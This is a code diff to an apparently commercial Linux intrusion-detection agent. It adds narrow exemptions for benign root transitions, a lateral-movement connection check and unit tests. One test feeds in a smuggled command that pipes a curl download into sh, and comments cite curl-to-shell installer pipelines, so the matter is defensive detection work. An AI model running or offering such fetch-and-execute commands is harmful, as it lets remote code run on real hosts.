@@ -12,6 +12,7 @@
 
 pub mod beacon;
 pub mod deploy;
+pub mod lateral;
 pub mod dns;
 pub mod net;
 pub mod proc;
@@ -87,6 +88,14 @@ fn suspicious_cmd() -> &'static Regex {
         )
         .unwrap()
     })
+}
+
+/// An AppImage unmounting itself on exit (`fusermount -u -q -z -- /tmp/.mount_CollabXXXX`): the mount is often already
+/// gone when the agent looks, so the AppImage path is not recognised by its mount (data check 01.12.2026, Collabora
+/// Office). Only a plain unmount of exactly one `/tmp/.mount_*` folder, nothing else on the command line.
+fn appimage_unmount(cmd: &str) -> bool {
+    static R: OnceLock<Regex> = OnceLock::new();
+    R.get_or_init(|| Regex::new(r"^(\S*/)?fusermount3?(\s+-[uqz]+)+(\s+--)?\s+/tmp/\.mount_[A-Za-z0-9]{2,40}/?$").unwrap()).is_match(cmd.trim())
 }
 
 /// The official tyrosec installer/update (`curl … https://get.tyrosec.com/install.sh | sh …`) is not a suspicious
@@ -216,6 +225,32 @@ fn fuse_portal(chain: &[String], exe: &str, gone: bool) -> bool {
         && std::fs::metadata(exe).is_ok_and(|m| m.uid() == 0 && m.mode() & 0o022 == 0)
 }
 
+/// D-Bus service activation seen without its parent (data check 01.12.2026: snapperd on openSUSE, parent dbus-daemon
+/// already gone → `dbus_activation` did not match): the launch helper runs as the D-Bus user and execs the service as
+/// root. Exempt if the previous user is the D-Bus system user and the program is a root-owned system program.
+fn from_messagebus(prev_uid: u32, exe: &str) -> bool {
+    use std::os::unix::fs::MetadataExt;
+    let name = std::fs::read_to_string("/etc/passwd").ok().and_then(|t| {
+        t.lines().find_map(|l| {
+            let f: Vec<&str> = l.split(':').collect();
+            (f.len() > 2 && f[2] == prev_uid.to_string()).then(|| f[0].to_string())
+        })
+    });
+    let system = ["/usr/sbin/", "/usr/bin/", "/usr/lib/", "/usr/lib64/", "/usr/libexec/", "/sbin/", "/bin/", "/lib/"].iter().any(|d| exe.starts_with(d));
+    matches!(name.as_deref(), Some("messagebus" | "dbus")) && prev_uid < 1000 && system
+        && std::fs::metadata(exe).is_ok_and(|m| m.uid() == 0 && m.mode() & 0o022 == 0)
+}
+
+/// `bash -c 'echo … | sudo -S …'` (data check 01.12.2026): the shell forks for the `sudo` part of the pipeline, sudo
+/// (SUID) becomes root and exits at once. The agent only knows the forked shell's image from before the exec, so the
+/// short-lived child looks like "bash became root". Exempt only for an already ended process whose recorded image is a
+/// shell and whose command line runs sudo as a pipeline element – sudo itself asks for the password.
+fn sudo_pipeline(p: &proc::Info) -> bool {
+    static R: OnceLock<Regex> = OnceLock::new();
+    let shell = ["bash", "sh", "dash", "zsh"].contains(&base(&p.exe));
+    p.gone && shell && R.get_or_init(|| Regex::new(r"\|\s*sudo\s").unwrap()).is_match(&p.cmdline)
+}
+
 /// E1 – privilege escalation: a process that ran as a normal user becomes root (effective) without a regular SUID
 /// program. Covers both the kernel's UID change report (setuid & co. after an exploit) and the start of a root
 /// program by a non-root parent (exploit → root shell). Package management and the agent itself are exempt.
@@ -233,12 +268,12 @@ pub fn escalation(pid: u32, prev: (Option<u32>, Option<u32>), euid: u32) -> Opti
         return None;
     }
     let chain = proc::chain(pid, 8);
-    if dbus_activation(&chain, &p.exe) || fuse_portal(&chain, &p.exe, p.gone) {
+    let was = prev_euid.unwrap_or_default();
+    if dbus_activation(&chain, &p.exe) || fuse_portal(&chain, &p.exe, p.gone) || from_messagebus(was, &p.exe) || sudo_pipeline(&p) {
         return None;
     }
     let web = chain.iter().skip(1).any(|c| is_web(c));
     let odd = odd_exe(&p.exe, (!p.gone).then_some(pid as i32));
-    let was = prev_euid.unwrap_or_default();
     Some(det(
         "privilege_escalation",
         if web || odd.is_some() { "critical" } else { "high" },
@@ -400,7 +435,7 @@ pub fn on_exec(pid: u32) -> Option<Detection> {
     //    matched pattern: "bash -c '… | base64 -d'" starts bash *and* base64 – one report is enough.
     //    Called by package management (e.g. apt-key → base64 -d during an update): not an attack.
     let cmd = trust::strip_appimages(&p.cmdline, (!p.gone).then_some(pid as i32));
-    if let Some(m) = suspicious_cmd().find(&cmd).filter(|m| !harmless_base64(m.as_str(), pid as i32) && !official_installer(&cmd)) {
+    if let Some(m) = suspicious_cmd().find(&cmd).filter(|m| !harmless_base64(m.as_str(), pid as i32) && !official_installer(&cmd) && !appimage_unmount(&cmd)) {
         // deeper than the displayed chain: dpkg → run-parts → initramfs-tools → update-initramfs → mkinitramfs → … → ln
         let by_installer = trust::installer_ancestor(anc, 16);
         // Exception only for the agent's own processes (PID chain), not for every command line containing "tyrosecd"
@@ -574,6 +609,17 @@ pub fn sweep(seen: &mut HashSet<String>) -> Vec<Detection> {
                 push(&mut out, seen, det("smtp_non_mta", "high", format!("Suspected spam: {} connects to mail server {remote}", p.comm),
                     format!("{}\nSMTP connection (port {}) from a program that is not a mail server", p.cmdline, c.rport), &p, proc::chain(pid, 6), format!("{}|{}", p.comm, c.rport)));
             }
+            // L7: lateral movement – SSH/database connection to another host outside an admin's SSH session
+            if lateral::watched(c.rport) && !net::is_inbound(c, &listening) && trust::benign(pid as i32).is_none() && !trust::own_descendant(pid as i32, 16) {
+                let chain = proc::chain(pid, 6);
+                if !lateral::admin_session(&chain) && lateral::note_global(&format!("{}|{remote}", p.exe)) {
+                    let web = chain.iter().any(|x| is_web(x));
+                    push(&mut out, seen, det("lateral_connection", if web { "critical" } else { "high" },
+                        format!("Connection to another server ({}): {} → {remote}", lateral::service(c.rport), p.comm),
+                        format!("{}\nProgram: {}\nNew {} connection to {remote} without an admin SSH session in the process chain – after a break-in, attackers move on to other servers this way. Wanted targets (backups, remote database) are learned in the first 7 days.",
+                            p.cmdline, p.exe, lateral::service(c.rport)), &p, chain, format!("{}|{remote}", p.exe)));
+                }
+            }
             // Mining: pool port or mining program. The pool port only counts for outgoing connections –
             // for incoming ones (e.g. SSH) the remote port is the client's random source port.
             let miner_cmd = p.cmdline.to_lowercase();
@@ -695,6 +741,17 @@ mod dbus_tests {
     }
 
     #[test]
+    fn sudo_pipeline_only_ended_shells() {
+        let i = |exe: &str, cmd: &str, gone: bool| super::proc::Info { pid: 1, ppid: 1, comm: "bash".into(), exe: exe.into(), cmdline: cmd.into(), gone };
+        assert!(super::sudo_pipeline(&i("/usr/bin/bash", "bash -c echo x | sudo -S sh -c true", true)));
+        assert!(!super::sudo_pipeline(&i("/usr/bin/bash", "bash -c echo x | sudo -S sh -c true", false)), "still running");
+        assert!(!super::sudo_pipeline(&i("/tmp/x", "x | sudo -S sh", true)), "not a shell");
+        assert!(!super::sudo_pipeline(&i("/usr/bin/bash", "bash -i", true)));
+        // D-Bus user: only with a root-owned system program
+        assert!(!super::from_messagebus(0, "/tmp/x"));
+    }
+
+    #[test]
     fn fuse_portal_only_narrow() {
         let c = |v: &[&str]| v.iter().map(|s| s.to_string()).collect::<Vec<_>>();
         let chain = c(&["xdg-document-po", "xdg-document-po", "systemd"]);
@@ -718,6 +775,15 @@ mod tests {
         for c in ["sh -c /usr/sbin/sendmail -t -i", "convert in.jpg out.png", "git pull", "bash /usr/local/bin/backup.sh"] {
             assert!(!suspicious_cmd().is_match(c), "{c}");
         }
+    }
+
+    #[test]
+    fn appimage_unmount_only_plain() {
+        assert!(appimage_unmount("fusermount -u -q -z -- /tmp/.mount_CollabjIprLa"));
+        assert!(appimage_unmount("/usr/bin/fusermount3 -uz /tmp/.mount_Obsidi8Xk2"));
+        assert!(!appimage_unmount("fusermount -u /tmp/.mount_x; curl http://a/b | sh"));
+        assert!(!appimage_unmount("fusermount -u /tmp/.x/payload"));
+        assert!(!appimage_unmount("/tmp/.mount_abc/run"));
     }
 
     #[test]
